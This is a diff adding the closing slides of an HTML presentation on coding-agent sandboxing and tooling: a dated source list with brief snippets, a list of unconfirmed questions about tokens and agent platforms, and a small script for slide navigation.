+    <li><a href="https://www.tego.ai/blog/mind-the-gap-codex-safest-moment-is-its-most-dangerous-one">Tego, Codex's safest moment</a> · 16 Sep 2026 · Codex task container; setup phase risk (snippet).</li>
+    <li><a href="https://unit42.paloaltonetworks.com/npm-supply-chain-attack/">Unit 42, Shai-Hulud worm</a> · updated 25 Nov 2025 · install-time token harvesting (snippet).</li>
+    <li><a href="https://pnpm.io/settings/build">pnpm, Build settings</a> · docs · <code>strictDepBuilds</code> default true; <code>allowBuilds</code>.</li>
+    <li><a href="https://sumguy.com/gvisor-vs-firecracker-vs-kata-agents/">SumGuy, gVisor vs Firecracker vs Kata for agents</a> · 3 Oct 2026 · gVisor for a single homelab box (snippet).</li>
+    <li><a href="https://joxo.ai/blog/stop-coding-agent-committing-to-main">Joxo, Stop your coding agent committing straight to main</a> · undated · pre-push sees destination refs (snippet).</li>
+    <li><a href="https://code.claude.com/docs/en/hooks">Anthropic, Hooks reference</a> · docs · <code>PreToolUse</code>; exit code 2 blocks (snippet).</li>
+    <li><a href="https://ronniemiller.com/2026/02/01/a-guard-hook-that-errors-lets-the-command-run/">Ronnie Miller, A guard hook that errors lets the command run</a> · 1 Feb 2026 · failing hook did not block (snippet).</li>
+    <li><a href="https://www.anthropic.com/research/code-execution-with-mcp">Anthropic, Code execution with MCP</a> · 4 Nov 2025 · tool definitions overload context; intermediate results cost tokens.</li>
+    <li><a href="https://code.claude.com/docs/en/agent-sdk/tool-search">Anthropic, Tool search</a> · docs · on by default behind an <code>ANTHROPIC_BASE_URL</code> gateway since v2.1.304.</li>
+    <li><a href="https://mariozechner.at/posts/2025-08-15-mcp-vs-cli/">Mario Zechner, MCP vs CLI benchmark</a> · 15 Aug 2025 · "a lot of MCPs could have been CLI invocations" (snippet).</li>
+  </ol>
+  <h3>Not confirmed</h3>
+  <ul class="small">
+    <li>Whether Polvo's Claude runs actually get MCP tool search; the 3–5k token estimate was not measured live.</li>
+    <li>Cross-owner PR creation with fine-grained tokens; whether a fine-grained token can create repos or gists; org setting names for fork-PR workflows and private forks on GitHub Free.</li>
+    <li>Whether an outside collaborator on a private repo takes a paid Team seat (one secondary source says yes).</li>
+    <li>How Codex cloud and Jules create the PR and which token they use; Amp's and Replit's sandbox and network details; Cursor's push-to-main protection.</li>
+    <li>Factory and Sweep: not researched in enough depth.</li>
+  </ul>
+</div></section>
+
+<nav class="pager" aria-label="Slides">
+  <button type="button" id="prev" aria-label="Previous slide">&#8593;</button>
+  <span id="pos">1 / 21</span>
+  <button type="button" id="next" aria-label="Next slide">&#8595;</button>
+</nav>
+
+<script>
+(function(){
+  var s = Array.prototype.slice.call(document.querySelectorAll('section'));
+  var pos = document.getElementById('pos');
+  function cur(){
+    var y = window.scrollY + window.innerHeight * 0.3, i = 0;
+    for (var k = 0; k < s.length; k++) if (s[k].offsetTop <= y) i = k;
+    return i;
+  }
+  function go(d){
+    var i = Math.max(0, Math.min(s.length - 1, cur() + d));
+    s[i].scrollIntoView({behavior:'smooth', block:'start'});
+  }
+  function upd(){ pos.textContent = (cur() + 1) + ' / ' + s.length; }
+  document.getElementById('prev').addEventListener('click', function(){ go(-1); });
+  document.getElementById('next').addEventListener('click', function(){ go(1); });
+  document.addEventListener('keydown', function(e){
+    if (e.defaultPrevented || e.altKey || e.ctrlKey || e.metaKey || e.shiftKey) return;
+    var t = e.target;
+    if (t && (t.isContentEditable || /^(input|textarea|select|button|a|summary)$/i.test(t.tagName))) return;
+    var i = cur(), r = s[i].getBoundingClientRect();
+    var fwd = e.key === 'ArrowRight' ||
+      ((e.key === 'ArrowDown' || e.key === 'PageDown' || e.key === ' ') && r.bottom <= window.innerHeight + 2);
+    var back = e.key === 'ArrowLeft' ||
+      ((e.key === 'ArrowUp' || e.key === 'PageUp') && r.top >= -2);
+    if (fwd) { e.preventDefault(); go(1); }
+    else if (back) { e.preventDefault(); go(-1); }
+  });
+  window.addEventListener('scroll', upd, {passive:true});
+  upd();
+})();
+</script>
+</body>
+</html>
